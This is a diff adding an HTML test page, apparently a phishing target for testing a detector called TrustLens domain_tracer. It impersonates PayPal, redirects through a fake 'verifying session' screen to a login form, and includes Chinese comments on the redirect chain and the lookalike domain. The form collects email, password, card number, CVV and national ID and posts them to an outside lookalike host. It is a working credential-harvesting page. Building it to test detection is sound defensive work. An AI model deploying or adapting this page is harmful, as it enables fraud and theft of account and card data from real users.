@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html lang="zh-TW">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>PayPal - Verify Your Account</title>
+  <!--
+    靶機 5：多層跳轉 + 短網址偽裝測試
+
+    實際部署時的攻擊流程：
+    短網址 (bit.ly/xxx) → 中繼頁 A (meta refresh) → 中繼頁 B (JS redirect)
+    → 最終落點 (login.paypal.com.verify-account.xyz)
+
+    此靶機模擬中繼頁 A 的行為，透過 meta refresh 與 JS 雙重跳轉。
+    由於是靜態測試，跳轉目標設為 "#final-landing"（不會真正離開頁面），
+    但 TrustLens domain_tracer 工具在追蹤真實部署版本時，
+    會偵測到：
+      1. 多層跳轉（redirect_chain 長度 >= 3）
+      2. 跨網域轉址（短網址域 ≠ 最終落點域）
+      3. 品牌關鍵字偽冒（子網域含 "paypal" 但主域為 .xyz）
+      4. 高風險 TLD (.xyz)
+  -->
+
+  <!-- 中繼跳轉 meta refresh（3 秒後跳轉） -->
+  <meta http-equiv="refresh" content="3;url=#final-landing">
+
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: "Helvetica Neue", Arial, sans-serif;
+      background: #f5f7fa;
+      min-height: 100vh;
+    }
+
+    /* 仿 PayPal 頂部 */
+    .pp-header {
+      background: #003087;
+      padding: 14px 30px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+    .pp-header .pp-logo {
+      font-size: 24px;
+      font-weight: bold;
+      color: #fff;
+      letter-spacing: 1px;
+    }
+    .pp-header .pp-logo span { color: #009cde; }
+    .pp-header .pp-nav a {
+      color: rgba(255,255,255,0.8);
+      text-decoration: none;
+      margin-left: 20px;
+      font-size: 14px;
+    }
+
+    /* 跳轉等待畫面 */
+    .redirect-page {
+      max-width: 500px;
+      margin: 60px auto;
+      text-align: center;
+    }
+    .spinner {
+      width: 50px; height: 50px;
+      border: 4px solid #e0e0e0;
+      border-top: 4px solid #003087;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 20px;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    .redirect-page h2 { font-size: 18px; color: #333; margin-bottom: 10px; }
+    .redirect-page p { font-size: 14px; color: #666; margin-bottom: 6px; }
+    .redirect-page .security-badge {
+      display: inline-block;
+      background: #e8f5e9;
+      color: #2e7d32;
+      padding: 6px 14px;
+      border-radius: 20px;
+      font-size: 12px;
+      margin-top: 16px;
+    }
+
+    /* 最終落點：仿 PayPal 登入頁 */
+    .landing-page {
+      display: none;
+      max-width: 440px;
+      margin: 40px auto;
+    }
+    .landing-page.active { display: block; }
+
+    .pp-card {
+      background: #fff;
+      border-radius: 10px;
+      box-shadow: 0 4px 20px rgba(0,0,0,0.12);
+      overflow: hidden;
+    }
+    .pp-card .card-top {
+      text-align: center;
+      padding: 30px;
+      border-bottom: 1px solid #eee;
+    }
+    .pp-card .card-top .logo-large {
+      font-size: 32px;
+      font-weight: bold;
+      color: #003087;
+      letter-spacing: 2px;
+    }
+    .pp-card .card-top .logo-large span { color: #009cde; }
+
+    .pp-card .card-body { padding: 28px 24px; }
+
+    .pp-card .warning {
+      background: #fff8e1;
+      border: 1px solid #ffca28;
+      border-radius: 6px;
+      padding: 12px;
+      margin-bottom: 20px;
+      font-size: 13px;
+      color: #795548;
+      text-align: center;
+    }
+
+    .pp-card .form-group { margin-bottom: 14px; }
+    .pp-card .form-group label {
+      display: block;
+      font-size: 13px;
+      color: #333;
+      margin-bottom: 5px;
+      font-weight: 500;
+    }
+    .pp-card .form-group input {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      font-size: 14px;
+    }
+    .pp-card .form-group input:focus {
+      border-color: #003087;
+      outline: none;
+      box-shadow: 0 0 0 2px rgba(0,48,135,0.15);
+    }
+
+    .pp-card .section-label {
+      font-size: 14px;
+      font-weight: bold;
+      color: #003087;
+      margin: 20px 0 12px;
+      padding-bottom: 6px;
+      border-bottom: 1px solid #eee;
+    }
+
+    .pp-card .form-row { display: flex; gap: 10px; }
+    .pp-card .form-row .form-group { flex: 1; }
+
+    .btn-pp {
+      display: block;
+      width: 100%;
+      padding: 14px;
+      background: #0070ba;
+      color: #fff;
+      border: none;
+      border-radius: 24px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      margin-top: 20px;
+      transition: background 0.2s;
+    }
+    .btn-pp:hover { background: #005ea6; }
+
+    .pp-card .card-footer {
+      border-top: 1px solid #eee;
+      padding: 14px;
+      text-align: center;
+      font-size: 11px;
+      color: #aaa;
+    }
+
+    .bottom-links {
+      text-align: center;
+      margin-top: 20px;
+      font-size: 12px;
+    }
+    .bottom-links a { color: #0070ba; text-decoration: none; margin: 0 8px; }
+  </style>
+</head>
+<body>
+
+  <div class="pp-header">
+    <div class="pp-logo">Pay<span>Pal</span></div>
+    <div class="pp-nav">
+      <a href="#">Personal</a>
+      <a href="#">Business</a>
+      <a href="#">Help</a>
+    </div>
+  </div>
+
+  <!-- 中繼跳轉等待畫面 -->
+  <div class="redirect-page" id="redirect-screen">
+    <div class="spinner"></div>
+    <h2>Verifying your session...</h2>
+    <p>Please wait while we redirect you to the secure verification page.</p>
+    <p style="font-size:12px; color:#999;">This may take a few seconds.</p>
+    <div class="security-badge">&#128274; 256-bit SSL Encrypted Connection</div>
+  </div>
+
+  <!-- 最終落點：偽 PayPal 帳號驗證表單 -->
+  <div class="landing-page" id="landing">
+    <div class="pp-card">
+      <div class="card-top">
+        <div class="logo-large">Pay<span>Pal</span></div>
+        <p style="font-size:13px; color:#666; margin-top:8px;">Account Verification Required</p>
+      </div>
+
+      <div class="card-body">
+        <div class="warning">
+          &#9888; We detected unusual activity on your account. Please verify your identity
+          and payment information to restore full access.
+        </div>
+
+        <!-- 釣魚表單 — 竊取 PayPal 帳密 + 信用卡 -->
+        <form action="https://paypal-account-verify.xyz/api/submit" method="POST">
+
+          <div class="form-group">
+            <label for="pp_email">Email Address</label>
+            <input id="pp_email" name="email" type="email" placeholder="your@email.com" required>
+          </div>
+          <div class="form-group">
+            <label for="pp_pass">Password</label>
+            <input id="pp_pass" name="password" type="password" placeholder="Enter your PayPal password" required>
+          </div>
+
+          <div class="section-label">Verify Payment Method</div>
+
+          <div class="form-group">
+            <label for="pp_card">Credit or Debit Card Number</label>
+            <input id="pp_card" name="card_number" type="text" placeholder="xxxx xxxx xxxx xxxx" autocomplete="cc-number" required>
+          </div>
+          <div class="form-row">
+            <div class="form-group">
+              <label for="pp_exp">Expiration Date</label>
+              <input id="pp_exp" name="exp_date" type="text" placeholder="MM/YY" autocomplete="cc-exp" required>
+            </div>
+            <div class="form-group">
+              <label for="pp_cvv">CVV</label>
+              <input id="pp_cvv" name="cvv" type="password" placeholder="***" maxlength="4" autocomplete="cc-csc" required>
+            </div>
+          </div>
+          <div class="form-group">
+            <label for="pp_ssn">Last 4 digits of SSN (US) / National ID</label>
+            <input id="pp_ssn" name="national_id" type="text" placeholder="xxxx" maxlength="10">
+          </div>
+
+          <button type="submit" class="btn-pp">Verify and Restore Access</button>
+        </form>
+      </div>
+
+      <div class="card-footer">
+        &copy; 1999-2024 PayPal, Inc. All rights reserved.<br>
+        PayPal Pte. Ltd. is licensed by the Monetary Authority of Singapore.
+      </div>
+    </div>
+
+    <div class="bottom-links">
+      <a href="#">Privacy</a>
+      <a href="#">Legal</a>
+      <a href="#">Contact Us</a>
+    </div>
+  </div>
+
+  <!-- JS 跳轉（備援，與 meta refresh 雙管齊下） -->
+  <script>
+    setTimeout(function () {
+      document.getElementById("redirect-screen").style.display = "none";
+      document.getElementById("landing").classList.add("active");
+    }, 3000);
+  </script>
+
+</body>
+</html>
